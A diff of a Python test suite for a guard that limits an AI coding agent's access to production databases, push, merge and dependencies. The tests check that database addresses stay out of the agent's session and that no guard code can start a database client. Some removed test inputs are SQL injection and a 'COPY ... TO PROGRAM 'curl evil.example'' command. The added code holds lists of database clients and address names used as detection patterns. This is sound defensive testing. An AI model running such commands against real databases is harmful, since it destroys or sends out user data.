@@ -4,10 +4,13 @@ where it needs one. gh, the package registries, uv, psql and claude are fakes: n
 
 from __future__ import annotations
 
+import ast
 import json
 import os
+import re
 import stat
 import subprocess
+import sys
 import tomllib
 from collections.abc import Callable
 from datetime import date
@@ -16,6 +19,7 @@ from typing import Any
 
 import pytest
 
+from guard import roles
 from guard.tests.helpers import config_data, git, init_repo, log_lines, write_config
 from guard.wrappers import accept_edit, add_dep, agent_session, merge, prod_query, prompt_live, protect, push
 from guard.wrappers._common import Refused
@@ -35,11 +39,14 @@ GRANT_TEXT = (
 EMPTY_GRANT = "# 0008 · Draft\n- Date: 2026-12-14\n- The owner's words: \n- What changed: \n"
 REPOSITORY = "github.com/example/shop"  # the project's repository (R054), as `rekha identities` writes it
 GITHUB_URL = "https://github.com/example/shop.git"
+# The address variable today's reader used (R057: nothing in the guard reads it now; the launcher leaves it out).
+PROD_URL_NAME = "PROD_READONLY_DATABASE_URL"
+PROD_URL = "postgres://reader:s3cr%40t@db.example.org:6543/orders?sslmode=require"
 
 
 @pytest.fixture(autouse=True)
 def clean_env(monkeypatch: pytest.MonkeyPatch) -> None:
-    for name in ("REKHA_AGENT_LOGIN", "GH_TOKEN", "GITHUB_TOKEN", prod_query.URL_ENV):
+    for name in ("REKHA_AGENT_LOGIN", "GH_TOKEN", "GITHUB_TOKEN", PROD_URL_NAME):
         monkeypatch.delenv(name, raising=False)
 
 
@@ -120,7 +127,7 @@ def test_every_wrapper_logs_who_when_what(script: str, tmp_path: Path, monkeypat
     root = make_repo(tmp_path, level)
     fake = FakeRun({("gh", "api", "user"): (0, AGENT + "\n")})
     kwargs: dict[str, Any] = {"root": root}
-    if script in ("push", "merge", "protect", "agent_session", "prod_query", "add_dep"):
+    if script in ("push", "merge", "protect", "agent_session", "add_dep"):
         kwargs["run"] = fake
     if script == "add_dep":
         kwargs["opener"] = Registry()
@@ -132,8 +139,10 @@ def test_every_wrapper_logs_who_when_what(script: str, tmp_path: Path, monkeypat
     assert line["script"] == script
     assert line["who"] == f"agent:{AGENT}"
     assert line["ts"].endswith("Z") and line["ts"][:4].isdigit()
-    assert line["args"] == argv
-    assert line["decision_id"] == ("0099" if "--decision" in argv else None)
+    # R057: prod_query reads no argument, so it logs none (one could quote data or name an address)
+    reads_args = script != "prod_query"
+    assert line["args"] == (argv if reads_args else [])
+    assert line["decision_id"] == ("0099" if "--decision" in argv and reads_args else None)
     assert line["result"] == "refused"
     assert fake.others() in ([], [["gh", "api", "user"]])  # nothing acted
 
@@ -151,17 +160,14 @@ def test_a_person_is_logged_by_their_account_name(tmp_path: Path):
         ("merge", ["12"], "high"),
         ("prompt_live", ["summarise_order", "2"], "high"),
         ("accept_edit", ["tools/decision.py"], "high"),
-        ("prod_query", ["--file", "query.sql"], "medium"),
         ("add_dep", ["pypi", "orders-lib"], "high"),
     ],
 )
 @pytest.mark.parametrize("decision", [None, "0099", "0008", "7", "0007x", "٠٠٠٧"])
 def test_wrappers_needing_a_grant_refuse_without_an_existing_decision(
-    script: str, argv: list[str], level: str, decision: str | None, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    script: str, argv: list[str], level: str, decision: str | None, tmp_path: Path
 ):
     root = make_repo(tmp_path, level)
-    (root / "query.sql").write_text("SELECT count(*) FROM orders\n")
-    monkeypatch.setenv(prod_query.URL_ENV, "postgres://reader:pw@db.example.org/orders")
     fake = FakeRun()
     opened: list[str] = []
 
@@ -173,7 +179,6 @@ def test_wrappers_needing_a_grant_refuse_without_an_existing_decision(
         "merge": lambda a: merge.main(a, root=root, run=fake),
         "prompt_live": lambda a: prompt_live.main(a, root=root),
         "accept_edit": lambda a: accept_edit.main(a, root=root),
-        "prod_query": lambda a: prod_query.main(a, root=root, run=fake),
         "add_dep": lambda a: add_dep.main(a, root=root, run=fake, opener=opener),
     }
     args = argv + ([] if decision is None else ["--decision", decision])
@@ -203,12 +208,11 @@ SETUP_TEXT = (  # the first decision Rekha writes in every repo: no go-ahead for
         ("merge", ["12"], "high", "merge.py"),
         ("prompt_live", ["summarise_order", "2"], "high", "prompt_live.py"),
         ("accept_edit", ["tools/decision.py"], "high", "tools/decision.py"),
-        ("prod_query", ["--file", "query.sql"], "medium", "prod_query.py"),
         ("add_dep", ["pypi", "orders-lib"], "high", "orders-lib"),
     ],
 )
 def test_a_decision_about_something_else_grants_no_wrapper(
-    script: str, argv: list[str], level: str, named: str, tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+    script: str, argv: list[str], level: str, named: str, tmp_path: Path
 ):
     """R034: the yes is for one thing. The setup decision in every repo, a "no" that mentions the
     wrapper in the owner's words, or a yes for another step doesn't run this one."""
@@ -217,8 +221,6 @@ def test_a_decision_about_something_else_grants_no_wrapper(
     (decisions / "0001-initial-setup.md").write_text(SETUP_TEXT)
     other = f'# 0002 · No\n- Date: 2026-12-14\n- The owner\'s words: "no {named} for now"\n- What changed: nothing\n'
     (decisions / "0002-no.md").write_text(other)
-    (root / "query.sql").write_text("SELECT count(*) FROM orders\n")
-    monkeypatch.setenv(prod_query.URL_ENV, "postgres://reader:pw@db.example.org/orders")
     fake = FakeRun()
     opened: list[str] = []
 
@@ -230,7 +232,6 @@ def test_a_decision_about_something_else_grants_no_wrapper(
         "merge": lambda a: merge.main(a, root=root, run=fake),
         "prompt_live": lambda a: prompt_live.main(a, root=root),
         "accept_edit": lambda a: accept_edit.main(a, root=root),
-        "prod_query": lambda a: prod_query.main(a, root=root, run=fake),
         "add_dep": lambda a: add_dep.main(a, root=root, run=fake, opener=opener),
     }
     for grant in ("0001", "0002"):
@@ -1720,104 +1721,214 @@ def test_agent_session_refuses_without_a_login_or_an_https_remote(tmp_path: Path
     assert fake.others() == []
 
 
-# --- prod_query ------------------------------------------------------------------------------------
+def test_launcher_leaves_a_production_address_out_and_says_so(tmp_path: Path, capsys: Any):
+    """R057: the session never gets a production address, from the old reader's variable or any variable
+    named like one. The names are printed; a value is never printed, logged or passed on."""
+    root = https_repo(tmp_path)
+    env = {**OWNER_ENV, PROD_URL_NAME: PROD_URL}
+    fake = session_fake()
+    assert agent_session.main([], root=root, run=fake, env=env) == 0
+    out, err = capsys.readouterr()
+    assert "left out of the agent's session: PROD_READONLY_DATABASE_URL (a production address)\n" in out
+    for cmd, kw in fake.calls:
+        if cmd[0] != "git":  # gh's own token lookup, the identity checks and claude itself
+            assert PROD_URL_NAME not in kw["env"] and PROD_URL not in kw["env"].values(), cmd
 
-DB_URL = "postgres://reader:s3cr%40t@db.example.org:6543/orders?sslmode=require"
-ORDER_ID = "5f0c1a3e-7d2b-4c1e-9a7f-3b2d1c0e9f8a"
+    others = {"live_pg_dsn": PROD_URL, "REPLICA_POSTGRES_URI": PROD_URL, "Production_DB_URL": "x"}
+    fake = session_fake()
+    assert agent_session.main([], root=root, run=fake, env={**env, **others}) == 0
+    [(cmd, kw)] = [(c, k) for c, k in fake.calls if c[0] == "claude"]
+    assert not {PROD_URL_NAME, *others} & set(kw["env"])
+    printed = capsys.readouterr()
+    left = "PROD_READONLY_DATABASE_URL, Production_DB_URL, REPLICA_POSTGRES_URI, live_pg_dsn"
+    assert f"left out of the agent's session: {left} (production addresses)\n" in printed.out
+    shown = out + err + printed.out + printed.err + json.dumps(wrapper_log(root))
+    assert "s3cr" not in shown and "db.example.org" not in shown
 
 
-def csv_rows(count: int) -> str:
-    header = "id,status,total,note,created,paid,customer\n"
-    row = f'{ORDER_ID},PAID,12.50,"Leave it at the back door",2026-12-01 10:00:00+00,t,Asha Example\n'
-    return header + row * count
+def test_launcher_leaves_an_address_out_whatever_the_order_of_its_name(tmp_path: Path, capsys: Any):
+    """09-T1-review: `DATABASE_URL_PROD` is as common as `PROD_DATABASE_URL`. A suffix is left out too."""
+    root = https_repo(tmp_path)
+    suffixed = {"DATABASE_URL_PROD": PROD_URL, "DB_URL_PRODUCTION": PROD_URL, "DATABASE_URL_READ_ONLY": PROD_URL}
+    fake = session_fake()
+    assert agent_session.main([], root=root, run=fake, env={**OWNER_ENV, **suffixed}) == 0
+    for cmd, kw in fake.calls:
+        if cmd[0] != "git":
+            assert not set(suffixed) & set(kw["env"]) and PROD_URL not in kw["env"].values(), cmd
+    printed = capsys.readouterr()
+    left = "DATABASE_URL_PROD, DATABASE_URL_READ_ONLY, DB_URL_PRODUCTION"
+    assert f"left out of the agent's session: {left} (production addresses)\n" in printed.out
+    assert "db.example.org" not in printed.out + printed.err + json.dumps(wrapper_log(root))
 
 
-def query_repo(tmp_path: Path, monkeypatch: pytest.MonkeyPatch, level: str = "medium") -> Path:
+def test_launcher_keeps_the_local_database_address(tmp_path: Path, capsys: Any):
+    root = https_repo(tmp_path)
+    local = {
+        "DATABASE_URL": "postgres://orders:orders@localhost:5433/orders",
+        "TEST_DATABASE_URL": "postgres://orders@127.0.0.1:5433/test_orders",
+        "PGPORT": "5433",
+    }
+    fake = session_fake()
+    assert agent_session.main([], root=root, run=fake, env={**OWNER_ENV, **local}) == 0
+    [(cmd, kw)] = [(c, k) for c, k in fake.calls if c[0] == "claude"]
+    assert {name: kw["env"].get(name) for name in local} == local
+    assert "left out" not in capsys.readouterr().out
+
+
+# --- prod_query: switched off (R057) ---------------------------------------------------------------
+# Today's reader leaked (docs/research/prod-access.md), so it refuses at every level until plan 09's reader
+# is in, and never falls back to anything. Its query gate and cell filter moved to prodread/, unchanged
+# (test_prodread_gate.py).
+
+PROD_OFF = "production reads are switched off while the production reader is rebuilt (R057)"
+PROD_FIX = "ask the owner for the count or the id you need"
+OLD_RUNS = [
+    [],
+    ["--file", "query.sql", "--decision", GRANT],  # 0007 names prod_query.py: a grant changes nothing now
+    ["--file", "query.sql", "--decision", "0099"],
+    ["--file", "query.sql"],
+    ["--help"],
+    ["--file", "query.sql", "--url", PROD_URL],
+]
+STARTERS = (
+    "system", "popen", "fork", "forkpty", "posix_spawn", "posix_spawnp",
+    "execl", "execle", "execlp", "execlpe", "execv", "execve", "execvp", "execvpe",
+    "spawnl", "spawnle", "spawnlp", "spawnlpe", "spawnv", "spawnve", "spawnvp", "spawnvpe",
+)  # fmt: skip
+
+
+def no_programs(monkeypatch: pytest.MonkeyPatch) -> list[str]:
+    """Every way Python starts a program, refused and recorded (subprocess.run and the rest go through Popen)."""
+    started: list[str] = []
+
+    def start(*args: Any, **kwargs: Any) -> Any:
+        started.append(repr(args[:1]))
+        raise AssertionError(f"a program was started: {args[:1]!r}")
+
+    monkeypatch.setattr(subprocess, "Popen", start)
+    for name in STARTERS:
+        if hasattr(os, name):
+            monkeypatch.setattr(os, name, start)
+    return started
+
+
+@pytest.mark.parametrize("level", ["low", "medium", "high"])
+def test_prod_query_refuses_at_every_level_and_names_r057(
+    level: str, tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: Any
+):
     root = make_repo(tmp_path, level)
-    (root / "query.sql").write_text("SELECT id, status, total, note, created, paid, customer FROM orders;\n")
-    monkeypatch.setenv(prod_query.URL_ENV, DB_URL)
-    return root
+    (root / "query.sql").write_text("SELECT count(*) FROM orders\n")
+    started = no_programs(monkeypatch)
+    monkeypatch.setenv(PROD_URL_NAME, PROD_URL)
+    for argv in OLD_RUNS:
+        with pytest.raises(Refused) as refused:
+            prod_query.main(argv, root=root)
+        assert str(refused.value.code) == f"{PROD_OFF}\nFix: {PROD_FIX}", argv
+    assert started == []
+    assert capsys.readouterr().out == ""  # not even --help was read
+    lines = wrapper_log(root)
+    assert [(line["script"], line["args"], line["decision_id"], line["result"]) for line in lines] == [
+        ("prod_query", [], None, "refused")
+    ] * len(OLD_RUNS)  # every use is logged, with no argument: one could quote data or name an address
+    assert "db.example.org" not in json.dumps(lines)
 
 
-def test_prod_query_is_read_only_capped_and_hides_text(tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: Any):
-    root = query_repo(tmp_path, monkeypatch)
-    fake = FakeRun({("psql",): (0, csv_rows(101))})
-    assert prod_query.main(["--file", "query.sql", "--decision", GRANT], root=root, run=fake) == 0
+def test_prod_query_never_starts_psql(tmp_path: Path, monkeypatch: pytest.MonkeyPatch):
+    """No program at all, with or without the old variable set: as a file, with a psql first on PATH that
+    leaves a mark; in process, with every way Python starts a program refused."""
+    root = make_repo(tmp_path, "low")
+    (root / "query.sql").write_text("SELECT count(*) FROM orders\n")
+    mark = tmp_path / "psql-ran"
+    bin_dir = tmp_path / "bin"
+    bin_dir.mkdir()
+    (bin_dir / "psql").write_text(f"#!/bin/sh\ntouch '{mark}'\n")
+    (bin_dir / "psql").chmod(0o755)
+    for address in ({}, {PROD_URL_NAME: PROD_URL}):
+        env = {**os.environ, "PATH": f"{bin_dir}{os.pathsep}{os.environ['PATH']}", **address}
+        done = subprocess.run(
+            [sys.executable, str(Path(prod_query.__file__)), "--file", "query.sql", "--decision", GRANT],
+            cwd=root,
+            env=env,
+            capture_output=True,
+            text=True,
+            timeout=60,
+        )
+        assert done.returncode == 1, done.stderr
+        assert done.stderr.strip() == f"{PROD_OFF}\nFix: {PROD_FIX}"
+        assert not mark.exists()
 
-    [(cmd, kw)] = fake.calls
-    sql = cmd[cmd.index("--command") + 1]
-    assert sql.startswith("SELECT * FROM (") and sql.endswith(") AS rekha_query LIMIT 101")
-    assert "--no-psqlrc" in cmd and "--csv" in cmd
-    assert not any("s3cr" in part or "db.example.org" in part for part in cmd)
-    env = kw["env"]
-    assert "default_transaction_read_only=on" in env["PGOPTIONS"]
-    assert "statement_timeout=5000" in env["PGOPTIONS"]
-    assert (env["PGHOST"], env["PGPORT"], env["PGUSER"], env["PGDATABASE"]) == (
-        "db.example.org",
-        "6543",
-        "reader",
-        "orders",
-    )
-    assert env["PGPASSWORD"] == "s3cr@t" and env["PGSSLMODE"] == "require"
-    assert prod_query.URL_ENV not in env
-
-    out = capsys.readouterr().out
-    lines = out.strip().splitlines()
-    assert lines[0] == "id | status | total | note | created | paid | customer"
-    assert lines[1] == f"{ORDER_ID} | PAID | 12.50 | <hidden> | 2026-12-01 10:00:00+00 | t | <hidden>"
-    assert len([line for line in lines if line.startswith(ORDER_ID)]) == 100
-    assert "more than 100 rows" in out
-    assert "back door" not in out and "Asha" not in out and "s3cr" not in out
-    logged = json.dumps(wrapper_log(root))
-    assert "SELECT" not in logged and "s3cr" not in logged  # the query's text can quote data
-    assert wrapper_log(root)[-1]["result"] == "rows"
-
-
-@pytest.mark.parametrize(
-    "query",
-    [
-        "SELECT 1; DELETE FROM orders",
-        "DELETE FROM orders",
-        "UPDATE orders SET total = 0",
-        "WITH gone AS (DELETE FROM orders RETURNING id) SELECT count(*) FROM gone; ",
-        "COPY orders TO PROGRAM 'curl evil.example'",
-        "SET transaction_read_only = off",
-        "",
-    ],
-)
-def test_prod_query_refuses_anything_but_one_select(query: str, tmp_path: Path, monkeypatch: pytest.MonkeyPatch):
-    root = query_repo(tmp_path, monkeypatch)
-    (root / "query.sql").write_text(query)
-    fake = FakeRun({("psql",): (0, csv_rows(1))})
-    with pytest.raises(Refused):
-        prod_query.main(["--file", "query.sql", "--decision", GRANT], root=root, run=fake)
-    assert fake.others() == []
+    started = no_programs(monkeypatch)
+    for address in (None, PROD_URL):
+        if address is None:
+            monkeypatch.delenv(PROD_URL_NAME, raising=False)
+        else:
+            monkeypatch.setenv(PROD_URL_NAME, address)
+        with pytest.raises(Refused):
+            prod_query.main(["--file", "query.sql", "--decision", GRANT], root=root)
+    assert started == []
+    assert "db.example.org" not in json.dumps(wrapper_log(root))
 
 
-def test_prod_query_refuses_at_high_and_without_its_address(tmp_path: Path, monkeypatch: pytest.MonkeyPatch):
-    root = query_repo(tmp_path, monkeypatch, "high")
-    fake = FakeRun({("psql",): (0, csv_rows(1))})
-    with pytest.raises(Refused, match="High"):
-        prod_query.main(["--file", "query.sql", "--decision", GRANT], root=root, run=fake)
-    root = query_repo(tmp_path / "medium", monkeypatch)
-    monkeypatch.delenv(prod_query.URL_ENV)
-    with pytest.raises(Refused, match=prod_query.URL_ENV):
-        prod_query.main(["--file", "query.sql", "--decision", GRANT], root=root, run=fake)
-    monkeypatch.setenv(prod_query.URL_ENV, "mysql://reader@db.example.org/orders")
-    with pytest.raises(Refused):
-        prod_query.main(["--file", "query.sql", "--decision", GRANT], root=root, run=fake)
-    assert fake.others() == []
+def test_no_code_path_reads_a_database_address():
+    """R057: nothing in the guard tree reads the old reader's address or builds psql's settings from one. Only
+    the launcher (which leaves it out of the session), roles.py (which names it) and the tests name it. The
+    whole tree: core/guard here, tools/guard in a rendered repo."""
+    guard = Path(roles.__file__).resolve().parent
+    allowed = {guard / "wrappers" / "agent_session.py", guard / "roles.py"}
+    named = re.compile(rb"PROD_READONLY_DATABASE_URL|psql_env")
+    found = [
+        path.relative_to(guard).as_posix()
+        for path in sorted(guard.rglob("*"))
+        if path.is_file()
+        and path not in allowed
+        and not {"tests", "__pycache__"} & set(path.relative_to(guard).parts)
+        and named.search(path.read_bytes())
+    ]
+    assert found == []
+    assert sorted(p.name for p in allowed if named.search(p.read_bytes())) == ["agent_session.py", "roles.py"]
 
 
-def test_prod_query_hides_data_quoted_in_an_error(tmp_path: Path, monkeypatch: pytest.MonkeyPatch, capsys: Any):
-    root = query_repo(tmp_path, monkeypatch)
-    error = 'ERROR:  invalid input syntax for type integer: "Asha Example"\nDETAIL:  Key (email)=(asha@example.org)\n'
-    fake = FakeRun({("psql",): (1, "", error)})
-    with pytest.raises(Refused) as refused:
-        prod_query.main(["--file", "query.sql", "--decision", GRANT], root=root, run=fake)
-    shown = str(refused.value.code) + capsys.readouterr().err
-    assert "invalid input syntax" in shown
-    assert "Asha" not in shown and "asha@" not in shown
+DB_CLIENTS = {"psql", "pg_dump", "pg_dumpall", "pg_restore", "pgcli", "createdb", "dropdb", "mysql", "sqlite3"}
+DB_DRIVERS = {"sqlite3", "dbm", "psycopg", "psycopg2", "asyncpg", "pg8000", "pymysql", "MySQLdb", "sqlalchemy"}
+DB_SETTING = re.compile(r"PG[A-Z]{3,}|\w*DATABASE_URL|\w*DB_URL")  # psql's own variables, and an address by name
+
+
+def database_reach(source: str) -> list[str]:
+    """What in a Python source could reach a database: a client's name as a word on its own (an argv item),
+    a driver import, or the name of a variable that aims a client or holds an address."""
+    found: list[str] = []
+    for node in ast.walk(ast.parse(source)):
+        if isinstance(node, ast.Constant) and isinstance(node.value, str):
+            if node.value in DB_CLIENTS or DB_SETTING.fullmatch(node.value):
+                found.append(node.value)
+        elif isinstance(node, ast.Import):
+            found += [a.name for a in node.names if a.name.split(".")[0] in DB_DRIVERS]
+        elif isinstance(node, ast.ImportFrom) and (node.module or "").split(".")[0] in DB_DRIVERS:
+            found.append(node.module or "")
+    return found
+
+
+def test_no_guard_code_can_start_a_database_client():
+    """09-T1-review: the test above knows the old reader by the two names it used. This one reads the code, so
+    a reader that comes back under other names is caught too: outside the tests, no guard file names a database
+    client as a program, imports a database driver, or names psql's own variables or a database address. The
+    one exception is roles.py, which names the old variable so the launcher can leave it out. Plan 09's
+    production reader will be the one file allowed to run psql; until it is in, nothing here can."""
+    guard = Path(roles.__file__).resolve().parent
+    found = {
+        path.relative_to(guard).as_posix(): reach
+        for path in sorted(guard.rglob("*.py"))
+        if not {"tests", "__pycache__"} & set(path.relative_to(guard).parts)
+        and (reach := database_reach(path.read_text(encoding="utf-8")))
+    }
+    assert found == {"roles.py": [PROD_URL_NAME]}
+
+    # the check itself sees each way in
+    assert database_reach('run(["psql", "--csv"])') == ["psql"]
+    assert database_reach("import os\nurl = os.environ['ORDERS_DATABASE_URL']") == ["ORDERS_DATABASE_URL"]
+    assert database_reach("env['PGPASSWORD'] = pw") == ["PGPASSWORD"]
+    assert database_reach("import psycopg\nfrom sqlite3 import connect") == ["psycopg", "sqlite3"]
+    assert database_reach('"psql: could not connect"; x = "PGP"') == []
 
 
 def test_wrapper_files_are_executable_scripts():
